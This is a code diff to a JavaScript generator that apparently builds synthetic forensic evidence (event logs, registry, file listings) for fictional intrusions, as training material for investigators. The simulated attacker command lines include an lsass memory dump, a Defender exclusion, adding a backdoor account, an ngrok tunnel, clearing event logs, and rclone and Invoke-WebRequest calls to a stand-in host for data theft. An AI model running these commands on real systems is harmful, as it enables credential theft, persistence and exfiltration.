+        x.service("ScreenConnect Client (a1b2c3d4e5f6a7b8)", `"${SC}ScreenConnect.ClientService.exe" "?e=Access&y=Guest&h=relay.example.net&p=8041"`, at(16, "10:23:12"), S, 2);
+        x.installed("ScreenConnect Client (a1b2c3d4e5f6a7b8)", "25.2.4.9229", "ScreenConnect Software", at(16, "10:23:14"), SC);
+        x.shell(at(16, "10:31:14"), "SYSTEM", "Get-ComputerInfo | Select-Object CsName, OsName");
+        looked(x, "SYSTEM", 16, "10:40", SC + "ScreenConnect.ClientService.exe");
+        x.process(at(16, "10:53:10"), S, files + "netscan.exe", `"${files}netscan.exe"`, DESKTOP);
+        x.shell(at(17, "20:14:44"), "SYSTEM", `Invoke-WebRequest https://files.example.net/procdump64.exe -OutFile ${dump}`);
+        x.process(at(17, "20:15:30"), "SYSTEM", dump, "procdump64.exe -ma 716 C:\\ProgramData\\lsass.dmp", CMD);
+        x.service("AteraAgent", `"${atera}AteraAgent.exe"`, at(17, "20:40:10"), "SYSTEM", 2);
+        x.installed("AteraAgent", "1.8.7", "Atera networks", at(17, "20:40:12"), atera);
+        x.process(at(18, "22:06:30"), S, copier, `"${copier}"`, DESKTOP);
+        x.winscp(S, [{ name: "drop", host: "files.example.net", port: 22, user: "drop" }]);
+        x.typedPaths(S, ["C:\\Users\\Public", "C:\\Example Ltd\\Customers"], at(18, "22:07:20"));
+        x.process(at(18, "23:49:40"), "SYSTEM", CMD, "cmd.exe /c C:\\Users\\Public\\clean.bat", SC + "ScreenConnect.ClientService.exe");
+        x.sent(SC + "ScreenConnect.ClientService.exe", "SYSTEM", at(16, "10:23:30"), at(18, "23:50:00"), 21e7, 5e7);
+        x.sent(copier, S, at(18, "22:06:30"), at(18, "23:30:00"), 18.4e8, 21e6);
       },
     },
     {
@@ -345,14 +521,14 @@ window.JEB_SAMPLE = (() => {
         ["Thu 5 and Fri 6 Mar", "Looking around: network scanners, AdFind and SharpHound."],
         ["Mon 9 Mar", "Passwords: mimikatz, a memory dump, copies of the password registry files, and every saved password, key and vault opened."],
         ["Tue 10 Mar", "Moving to other machines with PsExec and Remote Desktop, tunnels out, and a copy of the Active Directory database."],
-        ["Wed 11 Mar", "Ways back in: scheduled tasks, start-up items, a sign-in script, and two programs with their created times set back."],
-        ["Thu 12 Mar", "The shares are read and packed into archives."],
+        ["Wed 11 Mar", "Ways back in: a new account named support, scheduled tasks, start-up items, a sign-in script, and two programs with their created times set back."],
+        ["Thu 12 Mar", "The shares are read, a USB drive is looked through, and archives are packed."],
         ["Fri 13 Mar", "Sending it out with MEGAsync, rclone and WinSCP."],
-        ["Sat 14 Mar", "Logs cleared, shadow copies removed, tools deleted."],
+        ["Sat 14 Mar", "Logs cleared, shadow copies removed, tools deleted. The backup agent's copy of two of the logs, from 02:00, was missed."],
         ["Fri 20 Mar", "Back again through AnyDesk."],
       ],
       tell() {
-        server({ end: 14, stolen: [9, 22], cleared: d(14, "02:02:09"), typed: d(10, "23:35:00") });
+        server({ end: 14, stolen: [9, 22], cleared: d(14, "02:02:09"), saved: d(14, "02:00:00"), typed: d(10, "23:35:00") });
       // Monday 2 March: a pasted command lets someone in.
       ran("mshta.exe", d(2, "14:02:11")); ran("finger.exe", d(2, "14:02:19")); ran("ct.exe", d(2, "14:02:24")); ran("wscript.exe", d(2, "14:03:20"));
       add(local(J) + "\\Temp", "ct.exe", 16e3, d(2, "14:02:17"));
@@ -404,7 +580,8 @@ window.JEB_SAMPLE = (() => {
       add(local(J) + "\\Microsoft\\Terminal Server Client\\Cache", "Cache0000.bin", 9e6, d(10, "21:48:00"), d(13, "22:40:00"));
       add(local(J) + "\\Microsoft\\Terminal Server Client\\Cache", "Cache0001.bin", 9e6, d(10, "22:10:00"), d(20, "09:25:00"));
       add(local(J) + "\\Microsoft\\Terminal Server Client\\Cache", "bcache24.bmc", 0, "2023-02-01 10:00:00");
-      add(PUB, "ngrok.exe", 25e6, d(10, "22:02:00")); add(local(J) + "\\ngrok", "ngrok.yml", 300, d(10, "22:03:00")); ran("ngrok.exe", d(10, "22:03:30"), d(13, "23:50:00"));
+      add(home(J) + "\\Documents", "Default.rdp", 2400, d(10, "21:44:50"));
+      add(PUB, "ngrok.exe", 25e6, d(10, "22:02:00")); add(local(J) + "\\ngrok", "ngrok.yml", 300, d(10, "22:03:00")); ran("ngrok.exe", d(10, "22:03:30"), d(13, "23:50:00")); add(home(J) + "\\Downloads", "ngrok-v3-stable-windows-amd64.zip", 11e6, d(10, "22:01:16"));
       add(PD + "\\ssh", "sshd_config", 2300, d(10, "22:20:00")); add(PD + "\\ssh", "administrators_authorized_keys", 600, d(10, "22:21:00"));
       add(PUB, "plink.exe", 9e5, d(10, "22:25:00"));
       add(PUB, "svhost.exe", 74e4, d(10, "22:42:11"));
@@ -425,13 +602,15 @@ window.JEB_SAMPLE = (() => {
       // Thursday 12 March: reading the shares and packing them up.
       for (const name of ["HR", "Staff files", "Payroll", "Payslips", "Pensions", "Finance", "Bank", "Customers", "Accounts", "Legal", "IT", "Admin", "passwords 2231.xlsx", "Removable Disk (E)"])
         add(roam(J) + "\\Microsoft\\Windows\\Recent", name + ".lnk", 900, d(12, clock(21)));
-      add(roam(J) + "\\Microsoft\\Windows\\Recent\\AutomaticDestinations", "5f7b5f1e01b83767.automaticDestinations-ms", 3e4, "2022-01-01 10:00:00", d(12, "23:22:30"));
+      add(roam(J) + "\\Microsoft\\Windows\\Recent\\AutomaticDestinations", RECENT_LIST, 3e4, "2022-01-01 10:00:00", d(12, "23:22:30"));
+      papers(J, this, 5, d(12, "23:22:30"));
       ran("7z.exe", d(12, "22:50:01"), d(12, "23:52:30")); ran("winrar.exe", d(12, "23:10:00"));
       add("PerfLogs", "hr_staff_files.7z", 24e8, d(12, "22:52:40"), d(12, "23:20:00"));
       add(PD, "customers.rar", 88e7, d(12, "23:12:00"), d(12, "23:30:00"));
       add(PUB, "finance_2026.7z", 11e8, d(12, "23:22:00"), d(12, "23:40:00"));
       add(W + "\\Temp", "payroll.zip", 61e7, d(12, "23:41:00"), d(12, "23:55:00"), "", "gone");
       // Friday 13 March: sending it out.
+      add(home(J) + "\\Downloads", "MEGAsyncSetup64.exe", 87e6, d(13, "22:18:46"));
       add(local(J) + "\\MEGAsync", "MEGAsync.exe", 5e7, d(13, "22:20:00")); add(local(J) + "\\Mega Limited\\MEGAsync", "MEGAsync.cfg", 4e3, d(13, "22:21:00"), d(13, "23:59:00")); ran("megasync.exe", d(13, "22:21:10"), d(13, "23:58:00"));
       add(PUB, "rclone.exe", 58e6, d(13, "22:38:10"), d(13, "22:38:10"), "", "gone");
       add(home(J) + "\\.config\\rclone", "rclone.conf", 620, d(13, "22:39:02"), d(13, "22:39:50"));
@@ -443,6 +622,88 @@ window.JEB_SAMPLE = (() => {
       add(PUB, "clean.bat", 300, d(14, "02:04:30"), d(14, "02:04:30"), "", "gone");
       for (const ext of ["7z", "rar", "exe"]) add("$Recycle.Bin\\S-1-5-21-1111111111-2222222222-3333333333-1104", `$I${hex(6)}.${ext}`, 130, d(14, "02:05:1" + ext.length));
       add(TASKS, "GoogleUpdaterTaskSystem127", 3400, d(20, "09:20:00"));
+      },
+      left(x) {
+        const pub = "C:\\Users\\Public\\", any = "C:\\Program Files (x86)\\AnyDesk\\AnyDesk.exe", support = "C:\\Program Files (x86)\\ScreenConnect Client (a1b2c3d4e5f6a7b8)\\";
+        const conf = `C:\\${home(J)}\\.config\\rclone\\rclone.conf`, mega = `C:\\${local(J)}\\MEGAsync\\`, update = `C:\\${roam(J)}\\update.exe`, intel = "C:\\ProgramData\\Intel\\svchost.exe", java = "C:\\ProgramData\\Oracle\\Java\\jusched.exe", python = `C:\\${local(J)}\\WPy64-31180\\python\\pythonw.exe`;
+        pasted(x, 2);
+        x.user(J).hand.push("cmd.exe", "powershell.exe", "anydesk.exe", "adfind.exe", "sharphound.exe", "mimikatz.exe", "mstsc.exe", "ngrok.exe", "7z.exe", "winrar.exe", "megasync.exe", "rclone.exe");
+        x.user(A).hand.push("winscp.exe");
+        // Wednesday 4 March: AnyDesk. The first call is turned away, the second let in.
+        x.visit(J, at(4, "19:00:50"), "https://anydesk.com/en/downloads/windows", "AnyDesk for Windows");
+        x.got(J, at(4, "19:01:34"), "https://download.anydesk.com/AnyDesk.exe", 53e5);
+        x.installed("AnyDesk", "ad 9.0", "AnyDesk Software GmbH", at(4, "19:02:12"), "C:\\Program Files (x86)\\AnyDesk\\");
+        x.service("AnyDesk", `"${any}" --service`, at(4, "19:02:14"), J, 2, "AnyDesk Service");
+        x.link("AnyDesk.lnk", { target: any, args: "--control" });
+        const calls = [[4, "19:07"], [5, "20:02"], [9, "21:55"], [13, "21:31"], [20, "09:12"]], CALLER = "731900245";
+        x.sessions([{ t: at(4, "19:05:00"), how: "REJECTED", id: CALLER }, ...calls.map(([day, time], i) => ({ t: at(day, time + ":00"), how: i ? "Password" : "User", id: CALLER }))]);
+        x.traces("ad_svc.trace", [{ t: at(4, "19:03:01"), says: "main - Service started" }, ...calls.flatMap(([day, time]) => [{ t: at(day, time + ":00") - 12, from: "198.51.100.77:51820" }, { t: at(day, time + ":00") - 6, accepted: true }]), { t: at(20, "09:31:00"), says: "main - Session closed" }]);
+        x.traces("ad.trace", [{ t: at(4, "19:02:30"), says: "main - Started" }, { t: at(5, "20:39:40"), received: true }, { t: at(13, "21:38:10"), sent: "C:\\Users\\Public" }, { t: at(13, "21:40:00"), says: "main - Window closed" }]);
+        x.sent(any, J, at(13, "21:30:20"), at(13, "21:59:00"), 34e7, 12e6);
+        // Thursday 5 and Friday 6 March: looking around.
+        for (const [time, name, line] of [["20:10:02", "whoami.exe", "whoami"], ["20:10:40", "nltest.exe", "nltest /dclist:example"], ["20:11:15", "systeminfo.exe", "systeminfo"], ["20:12:00", "quser.exe", "quser"], ["20:20:00", "dsquery.exe", "dsquery server"]]) x.process(at(5, time), J, "C:\\Windows\\System32\\" + name, line, CMD);
+        x.process(at(5, "20:31:10"), J, pub + "AdFind.exe", "AdFind.exe -h", CMD);
+        x.process(at(6, "21:03:10"), J, pub + "SharpHound.exe", "SharpHound.exe --help", CMD);
+        // Monday 9 March: passwords. Defender catches the first tool, so its folder is put out of Defender's sight.
+        x.caught(at(9, "22:01:30"), J, "HackTool:Win32/Mimikatz", "C:\\ProgramData\\mimikatz.exe"); x.caught(at(9, "22:10:20"), J, "HackTool:Win32/LaZagne", "C:\\Windows\\Temp\\lazagne.exe"); x.caught(at(10, "22:42:30"), J, "Trojan:Win32/MadeUp", pub + "svhost.exe");
+        x.shell(at(9, "22:01:48"), J, "Add-MpPreference -ExclusionPath C:\\ProgramData");
+        x.skipped("C:\\ProgramData", at(9, "22:01:50"));
+        x.process(at(9, "22:02:00"), J, "C:\\ProgramData\\mimikatz.exe", "mimikatz.exe", CMD);
+        x.process(at(9, "22:04:30"), J, "C:\\ProgramData\\procdump64.exe", "procdump64.exe -ma 716 C:\\Windows\\Temp\\lsass.dmp", CMD);
+        // Tuesday 10 March: other machines, and tunnels. ngrok ends on this machine, so who comes through it has this machine's own address.
+        x.process(at(10, "21:33:00"), J, pub + "PsExec64.exe", "PsExec64.exe \\\\WS01 cmd", CMD);
+        x.service("PSEXESVC", "%SystemRoot%\\PSEXESVC.exe", at(10, "21:33:03"), J, 3);
+        x.wentTo(J, "WS01", at(10, "21:45:00"), "WS01\\svc_backup"); x.wentTo(J, "10.0.0.31", at(13, "21:48:00"), "");
+        x.saved(J, "Default.rdp", { "full address": "WS01", username: "WS01\\svc_backup" });
+        x.shared(J, "\\\\WS01\\C$", at(10, "21:46:30"));
+        x.visit(J, at(10, "22:00:30"), "https://ngrok.com/download", "Download ngrok");
+        x.got(J, at(10, "22:01:10"), "https://files.example.net/ngrok-v3-stable-windows-amd64.zip", 11e6);
+        x.process(at(10, "22:03:30"), J, pub + "ngrok.exe", "ngrok.exe tcp 3389", CMD);
+        x.signIn(at(10, "22:08:10"), B, 10, "127.0.0.1"); x.session(B, at(10, "22:08:12"), at(10, "22:51:00"), "127.0.0.1");
+        x.sent(pub + "ngrok.exe", J, at(10, "22:03:30"), at(10, "23:50:00"), 12e7, 3e7);
+        x.putty(J, "tunnel", { host: "tunnel.example.net", user: "ops", t: at(10, "22:26:00") });
+        x.service("IntelGraphicsHelper", intel, at(10, "22:45:30"), J, 2, "Intel Graphics Helper");
+        x.service("ScreenConnect Client (a1b2c3d4e5f6a7b8)", `"${support}ScreenConnect.ClientService.exe" "?e=Access&y=Guest&h=relay.example.net&p=8041"`, at(10, "23:40:20"), J, 2);
+        x.installed("ScreenConnect Client (a1b2c3d4e5f6a7b8)", "25.2.4.9229", "ScreenConnect Software", at(10, "23:40:22"), support);
+        x.history(A, ["Get-Service", "Get-EventLog -LogName System -Newest 20", "Get-SmbShare", "Get-SmbOpenFile", "ipconfig /all", "Test-NetConnection WS01 -Port 3389"]);
+        // Wednesday 11 March: ways back in. The star has net ask for the password, so none is written down.
+        x.process(at(11, "20:05:09"), J, "C:\\Windows\\System32\\net.exe", "net user support * /add", CMD);
+        x.newAccount(X, J, at(11, "20:05:10"));
+        x.task("OneDrive Sync Helper", { who: J, command: update, args: "/background", trigger: "logon" });
+        x.task("WindowsUpdateCheck", { who: "SYSTEM", command: intel, args: "/check", trigger: "startup", hidden: true });
+        x.task("ChromeUpdateTaskUser", { who: J, command: "powershell.exe", args: `-WindowStyle Hidden -File C:\\${roam(J)}\\script.ps1`, trigger: "daily" });
+        x.link("updater.lnk", { target: java });
+        x.starts(J, "Updater", `"${update}" /background`, at(11, "20:24:20"));
+        x.starts("", "JavaUpdate", `"${java}"`, at(11, "20:22:20"));
+        // Thursday 12 March: the shares, a USB drive that was here once before, and the archives.
+        x.usb("Example", "Flash_Drive", "AA00112233445566", { first: seconds("2026-02-17 11:52:10"), last: at(12, "21:04:00"), out: at(12, "23:58:00") });
+        x.away.push([["This PC", "E:\\", "Staff copies"], at(12, "22:14:00")], [["This PC", "E:\\", "Payroll copies"], at(12, "22:19:00")]);
+        x.opened.push({ path: "E:\\Staff copies\\Contracts 2026.xlsx", t: at(12, "22:15:10") }, { path: "E:\\Payroll copies\\Pay run March 2026.xlsx", t: at(12, "22:20:40") });
+        x.typedPaths(J, ["E:\\", "C:\\PerfLogs", "\\\\WS01\\C$"], at(12, "22:13:20"));
+        x.process(at(12, "22:50:01"), J, "C:\\Program Files\\7-Zip\\7z.exe", "7z.exe a C:\\PerfLogs\\hr_staff_files.7z \"C:\\Example Ltd\\HR\"", CMD);
+        x.packed(J, ["C:\\Windows\\Temp\\payroll.zip", "C:\\Users\\Public\\finance_2026.7z", "C:\\PerfLogs\\hr_staff_files.7z"], at(12, "23:41:00"));
+        // Friday 13 March: sending it out.
+        x.shell(at(13, "22:05:50"), J, "powershell.exe -EncodedCommand " + ENCODED);
+        x.visit(J, at(13, "22:17:20"), "https://mega.nz/", "MEGA"); x.visit(J, at(13, "22:52:00"), "https://gofile.io/uploadFiles", "Gofile upload");
+        x.got(J, at(13, "22:18:40"), "https://mega.nz/MEGAsyncSetup64.exe", 87e6);
+        x.installed("MEGAsync", "5.2", "Mega Limited", at(13, "22:20:20"), mega, J);
+        x.history(J, ["whoami", "nltest /dclist:example", "cd C:\\Users\\Public", "Add-MpPreference -ExclusionPath C:\\ProgramData", ".\\ngrok.exe tcp 3389", "powershell.exe -EncodedCommand " + ENCODED, "dir C:\\PerfLogs",
+          "Invoke-WebRequest https://files.example.net/rclone.zip -OutFile C:\\Users\\Public\\rclone.zip"]);
+        x.process(at(13, "22:41:07"), J, pub + "rclone.exe", `rclone.exe copy C:\\PerfLogs offsite:archive --config ${conf}`, CMD);
+        x.process(at(13, "23:20:40"), J, pub + "rclone.exe", `rclone.exe copy "C:\\Example Ltd" offsite:shares --config ${conf}`, CMD);
+        x.rclone(J, { offsite: { type: "sftp", host: "files.example.net", user: "archive", pass: "made-up" }, spare: { type: "mega", user: "drop@example.net", pass: "made-up" } });
+        x.winscp(A, [{ name: "drop", host: "files.example.net", port: 22, user: "drop" }]);
+        x.savedCopy(A, { host: "files.example.net", user: "drop", t: at(13, "23:05:30") });
+        x.sent(mega + "MEGAsync.exe", J, at(13, "22:21:10"), at(13, "23:58:00"), 24.5e8, 41e6);
+        x.sent(pub + "rclone.exe", J, at(13, "22:41:07"), at(14, "01:58:22"), 71e8, 52e6);
+        x.sent(pub + "WinSCP.exe", A, at(13, "23:04:00"), at(13, "23:31:00"), 8.9e8, 9e6);
+        // Saturday 14 March: the logs. Friday 20 March: back again.
+        x.shell(at(14, "02:01:48"), J, "wevtutil cl Security; wevtutil cl System");
+        x.cleared(J, at(14, "02:02:09"));
+        x.process(at(20, "09:11:40"), J, any, `"${any}"`, DESKTOP);
+        x.task("GoogleUpdaterTaskSystem127", { who: J, command: python, args: "-m http.client", trigger: { kind: "daily", every: 60 } });
+        // A service with an old password fails over and over too: not every run of failures is somebody guessing.
+        for (let i = 0; i < 26; i++) x.failed(at(9, "00:00:20") + i * 3600, B, "10.0.0.31");
       },
     },
   ];
@@ -456,7 +717,6 @@ window.JEB_SAMPLE = (() => {
     seed = 4242 + STORIES.indexOf(chosen);  // each one is the same every time
     story = [];
     chosen.tell();
-    const [day, hour, what] = chosen.took, before = d(day, "00:00:00");
     let n = 0, entry = 100;
     const stamp = (text, zero) => (text ? `${text}.${zero ? "0000000" : 1000000 + (n++ * 7919) % 8999999}` : "");
     const quote = (text) => `"${text.replace(/"/g, '""')}"`;
@@ -472,7 +732,7 @@ window.JEB_SAMPLE = (() => {
       const [folder, name, bytes, created, changed, opened, flag, born] = row, dot = name.lastIndexOf("."), up = kept ? dir(folder) : 5;
       // Some deleted records have been used again since: only the change journal still has their names.
       const lost = kept && flag === "gone" && !/\.(7z|rar|zip)$/.test(name) && kept.lost++ % 2 === 0;
-      if (kept) kept.rows.push({ entry, up, folder, name, created, changed, flag, born, lost });
+      if (kept) kept.rows.push({ entry, up, folder, name, bytes, created, changed, flag, born, lost });
       const text = [entry++, 1, flag === "gone" ? "False" : "True", up, up === 5 ? 5 : 1, quote(folder ? ".\\" + folder : "."), quote(name), dot > 0 ? name.slice(dot) : "", Math.round(bytes), "False", "False",
         stamp(created, flag === "back"), stamp(born), stamp(changed), stamp(changed), stamp(opened)].join(",");
       return lost ? null : text;
@@ -480,7 +740,7 @@ window.JEB_SAMPLE = (() => {
     // Most of the files in those folders were opened in the two hours they were taken.
     const lines = rows.map(([path, bytes, when], i) => {
       const cut = path.lastIndexOf("\\");
-      return line([path.slice(3, cut), path.slice(cut + 1), bytes, when, when, what.test(path) && when < before && i % 3 ? d(day, `${two(hour + i % 2)}:${10 + i % 50}:${10 + i % 47}`) : when]);
+      return line([path.slice(3, cut), path.slice(cut + 1), bytes, when, when, openedAt([path, bytes, when], i, chosen.took)]);
     });
     const told = story.map(line).filter(Boolean);
     if (kept) Object.assign(kept, { dir, dirLines, chosen });
@@ -492,8 +752,8 @@ window.JEB_SAMPLE = (() => {
     return new File([text()], name, { type: "text/csv" });
   }
 
-  // ---- a made-up collection: the listing, with the change journal, Prefetch files and Recycle Bin records a
-  // collector would bring back with it. They are written in the files' own formats, so the page reads them as it
+  // ---- a made-up collection: the listing, with the change journal, Prefetch files, Recycle Bin records,
+  // registry hives, event logs, SRUM, shortcuts, tasks and small text files a collector would bring back with it. They are written in the files' own formats, so the page reads them as it
   // would real ones.
   const bytes = (size) => {
     const b = new Uint8Array(size), v = new DataView(b.buffer);
@@ -505,6 +765,303 @@ window.JEB_SAMPLE = (() => {
   const stampOf = (s) => new Date(s * 1000).toISOString().slice(0, 19).replace("T", " ");
   const fileTime = (stamp) => (seconds(stamp) + 11644473600) * 1e7; // a whole number of seconds, so it is exact
   const MADE = 0x100, GONE = 0x200, OLD = 0x1000, NEW = 0x2000, WROTE = 0x2, TIMES = 0x8000, CLOSE = 0x80000000;
+
+  // Where programs that have no line in the listing live.
+  const OFFICE = "Program Files\\Microsoft Office\\root\\Office16", CHROME = "Program Files\\Google\\Chrome\\Application";
+  const PLACES = { "7z.exe": "Program Files\\7-Zip", "winrar.exe": "Program Files\\WinRAR", "chrome.exe": CHROME, "msedge.exe": "Program Files (x86)\\Microsoft\\Edge\\Application",
+    "excel.exe": OFFICE, "winword.exe": OFFICE, "outlook.exe": OFFICE, "explorer.exe": W, "adfind.exe": PUB, "procdump64.exe": PD };
+  // Where the folders with a shortcut of their own are, under Example Ltd.
+  const SHARED = { HR: "HR", "Staff files": "HR\\Staff files", Payroll: "Payroll", Payslips: "Payroll\\Payslips", Pensions: "Payroll\\Pensions", Finance: "Finance", Bank: "Finance\\Bank", Customers: "Customers", Accounts: "Customers\\Accounts", Legal: "Legal", IT: "IT", Admin: "IT\\Admin" };
+  const AUDIT = "Microsoft-Windows-Security-Auditing", SCM = "Service Control Manager", RDP_LOG = "Microsoft-Windows-TerminalServices-LocalSessionManager", GUARD = "Microsoft-Windows-Windows Defender",
+    TIMER = "Microsoft-Windows-TaskScheduler", BITS = "Microsoft-Windows-Bits-Client", SHELL = "Microsoft-Windows-PowerShell", CLEARED = "http://manifests.microsoft.com/win/2004/08/windows/eventlog";
+  const CV = "Microsoft\\Windows NT\\CurrentVersion", WCV = "Microsoft\\Windows\\CurrentVersion\\", CS = "ControlSet001\\", SVC = CS + "Services\\", EXPLORER = "Software\\" + WCV + "Explorer\\";
+  const STICK = { drive: "removable", label: "BACKUP", serial: "1A2B-3C4D" };
+
+  // Windows' own records of the same days: registry hives, event logs, SRUM, shortcuts, tasks, histories and the
+  // tools' own logs. A story's ``left`` is given ``x`` and says what happened; what an ordinary machine has is
+  // added here. Every file is one the listing has a line for, and times come from those lines where they can.
+  // A kind whose maker is not there is left out.
+  function records({ rows: all, chosen }) {
+    const makers = window.TRAWL_MAKERS || {}, maker = (kind) => (makers[kind] ? makers[kind]() : null);
+    const reg = maker("registry"), evtx = maker("evtx"), srum = maker("srum"), links = maker("links"), browser = maker("browser"), text = maker("text"), out = [];
+    const put = (folder, name, content) => out.push({ file: new File([content], name), path: `C/${folder.replaceAll("\\", "/")}/${name}` });
+    const byName = new Map(), built = seconds(BUILT);
+    for (const r of all) { const low = r.name.toLowerCase(); if (!byName.has(low)) byName.set(low, []); byName.get(low).push(r); }
+    const lineOf = (name, folder) => {
+      const r = (byName.get(name.toLowerCase()) || []).find((o) => folder === undefined || o.folder === folder);
+      if (!r) throw new Error(`This story's listing has no line for ${name}.`);
+      return r;
+    };
+    const ends = seconds(lineOf("SOFTWARE", SYS + "\\config").changed);
+    // Each program's first and last run, as its newest Prefetch file has them, and where the program is.
+    const runs = new Map();
+    for (const r of all) {
+      if (r.folder !== PF) continue;
+      const exe = r.name.slice(0, r.name.lastIndexOf("-")).toLowerCase(), was = runs.get(exe), last = seconds(r.changed);
+      if (!was || last > was.last) runs.set(exe, { first: seconds(r.created), last });
+    }
+    const fileOf = (exe) => (byName.get(exe) || []).find((r) => r.folder !== PF);
+    const placeOf = (exe) => { const own = fileOf(exe); return `C:\\${own ? own.folder : PLACES[exe] || SYS}\\${own ? own.name : exe}`; };
+    const onDisk = (path) => path.replace(/^C:/, "\\Device\\HarddiskVolume3");
+
+    // ---- event logs
+    const logs = new Map();
+    const event = (channel, e) => { if (!logs.has(channel)) logs.set(channel, []); logs.get(channel).push(e); };
+    const hex64 = (value) => ({ type: "hex64", value }), hex32 = (value) => ({ type: "hex32", value }), sid = (value) => ({ type: "sid", value });
+    const guid = () => `${hex()}-${hex(4)}-${hex(4)}-${hex(4)}-${hex(12)}`.toLowerCase();
+    // "portal" is the account the staff web site runs as.
+    const sidOf = (who) => (who === "portal" ? "S-1-5-82-1111111111-2222222222-3333333333-1111111111-2222222222" : SIDS[who]);
+    const domainOf = (who) => (who === "SYSTEM" ? "NT AUTHORITY" : who === "portal" ? "IIS APPPOOL" : account(who).split("\\")[0]);
+    const by = (who) => ({ SubjectUserSid: sid(sidOf(who)), SubjectUserName: who, SubjectDomainName: domainOf(who), SubjectLogonId: hex64(who === "SYSTEM" ? 0x3e7 : 0x8dcdc) });
+    const windows = { SubjectUserSid: sid(SIDS.SYSTEM), SubjectUserName: "FS01$", SubjectDomainName: "EXAMPLE", SubjectLogonId: hex64(0x3e7) };
+    const audit = (id, t, data) => event("Security", { id, t, provider: AUDIT, level: 0, data });
+
+    const system = {}, software = {}, sam = {}, users = new Map(), webs = new Map(), typedIn = new Map(), usage = [], startup = new Map(), devices = [], services = [];
+    let wiped = 0;
+    const x = {
+      actor: J,       // whose hands the programs of the break-in ran under
+      shares: false,  // true when the folders were opened as \\FS01\HR and not as C:\Example Ltd\HR
+      away: [],       // folders on another drive: [where, when]
+      opened: [],     // files on another drive: { path, t }
+      viewer: [],     // TeamViewer sessions
+      // What an account did by hand: ``hand`` is the programs it started, ``keys`` the rest of its registry.
+      user(who) { if (!users.has(who)) users.set(who, { hand: [], keys: {} }); return users.get(who); },
+      // ---- signing in
+      signIn: (t, who, type, address = "-", station = "-") => audit(4624, t, { ...windows, TargetUserSid: sid(sidOf(who)), TargetUserName: who, TargetDomainName: domainOf(who), TargetLogonId: hex64(0x9a001), LogonType: type, LogonProcessName: type === 3 ? "Kerberos" : "User32 ",
+        AuthenticationPackageName: "Negotiate", WorkstationName: station, IpAddress: address, IpPort: address === "-" ? "-" : String(between(49200, 64000)), ElevatedToken: who === A || who === X ? "%%1842" : "%%1843" }),
+      failed: (t, who, address) => audit(4625, t, { ...windows, TargetUserSid: sid("S-1-0-0"), TargetUserName: who, TargetDomainName: "FS01", Status: hex32(0xc000006d), FailureReason: "%%2313", SubStatus: hex32(who === X || who === B || who === "administrator" ? 0xc000006a : 0xc0000064), LogonType: 3,
+        LogonProcessName: "NtLmSsp ", AuthenticationPackageName: "NTLM", WorkstationName: "-", IpAddress: address, IpPort: "0" }),
+      session(who, from, to, address) {
+        const SessionID = between(2, 9);
+        for (const [id, t, Address] of [[21, from, address], [22, from + 1, address], [24, to, address], [23, to + 4, ""]]) event(RDP_LOG + "/Operational", { id, t, provider: RDP_LOG, user: "EventXML", xmlns: "Event_NS", data: { User: account(who), SessionID, ...(Address ? { Address } : {}) } });
+      },
+      // ---- programs
+      process: (t, who, path, command, parent) => audit(4688, t, { ...by(who), NewProcessId: hex64(between(2000, 9000)), NewProcessName: path, TokenElevationType: "%%1936", ProcessId: hex64(between(2000, 9000)), CommandLine: command,
+        TargetUserSid: sid("S-1-0-0"), TargetUserName: "-", TargetDomainName: "-", TargetLogonId: hex64(0), ParentProcessName: parent }),
+      shell: (t, who, words) => event(SHELL + "/Operational", { id: 4104, t, provider: SHELL, level: 5, sid: sidOf(who), data: { MessageNumber: 1, MessageTotal: 1, ScriptBlockText: words, ScriptBlockId: guid(), Path: "" } }),
+      fetched: (t, who, url, name = "upd") => event(BITS + "/Operational", { id: 59, t, provider: BITS, sid: sidOf(who), data: { transferId: { type: "guid", value: `{${guid()}}` }, name, url, peer: "" } }),
+      caught: (t, who, threat, path) => event(GUARD + "/Operational", { id: 1116, t, provider: GUARD, level: 3, sid: SIDS.SYSTEM, data: { "Product Name": "Microsoft Defender Antivirus", "Threat Name": threat, "Severity Name": "High", "Category Name": threat.startsWith("Hack") ? "Tool" : "Trojan",
+        Path: "file:_" + path, "Detection User": account(who), "Action Name": "Not Applicable" } }),
+      skipped(path, t) {
+        event(GUARD + "/Operational", { id: 5007, t, provider: GUARD, level: 4, sid: SIDS.SYSTEM, data: { "Product Name": "Microsoft Defender Antivirus", "Old Value": "", "New Value": `HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\\${path} = 0x0` } });
+        software["Microsoft\\Windows Defender\\Exclusions\\Paths"] = { t, values: { [path]: 0 } };
+      },
+      // ---- ways back in
+      service(name, image, t, who, start, shown) {
+        services.push([name, image, t, start, shown]);
+        event("System", { id: 7045, t, provider: SCM, sid: sidOf(who), level: 4, data: { ServiceName: name, ImagePath: image, ServiceType: "user mode service", StartType: start === 2 ? "auto start" : "demand start", AccountName: "LocalSystem" } });
+      },
+      task(name, { who, command, args, trigger, hidden }) {
+        const date = seconds(lineOf(name, TASKS).created), author = who === "SYSTEM" ? who : account(who), esc = (s) => s.replace(/&/g, "&amp;").replace(/"/g, "&quot;");
+        if (links) put(TASKS, name, links.task({ name, date, author, command, args, runAs: author, hidden, trigger }));
+        audit(4698, date, { ...by(who), TaskName: "\\" + name, TaskContent: `<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Actions><Exec><Command>${esc(command)}</Command>${args ? `<Arguments>${esc(args)}</Arguments>` : ""}</Exec></Actions></Task>` });
+        event(TIMER + "/Operational", { id: 106, t: date, provider: TIMER, sid: sidOf(who), data: { TaskName: "\\" + name, UserContext: author } });
+      },
+      // The Run key, of one account or of the machine when ``who`` is empty.
+      starts(who, name, command, t) { (who ? x.user(who).keys : software)[(who ? "Software\\" : "") + WCV + "Run"] = { t, values: { [name]: command } }; },
+      link(name, given) { startup.set(name, given); },
+      account(who, { made, set = "", last = "", failed = "", times = 0, off = false }) {
+        if (!reg) return;
+        const rid = { [A]: 500, Guest: 501, DefaultAccount: 503, [B]: 1001, [X]: 1002 }[who], when = (stamp) => (stamp ? seconds(stamp) : 0), key = "SAM\\Domains\\Account\\Users\\";
+        sam[key + "Names\\" + who] = { t: seconds(made), values: { "": reg.samRid(rid) } };
+        sam[key + rid.toString(16).toUpperCase().padStart(8, "0")] = { values: { F: reg.samUser({ rid, lastSignIn: when(last), passwordSet: when(set), lastFailed: when(failed), signIns: times, off }) } };
+      },
+      newAccount(who, maker, t) {
+        audit(4720, t, { TargetUserName: who, TargetDomainName: "FS01", TargetSid: sid(SIDS[who]), ...by(maker), PrivilegeList: "-", SamAccountName: who });
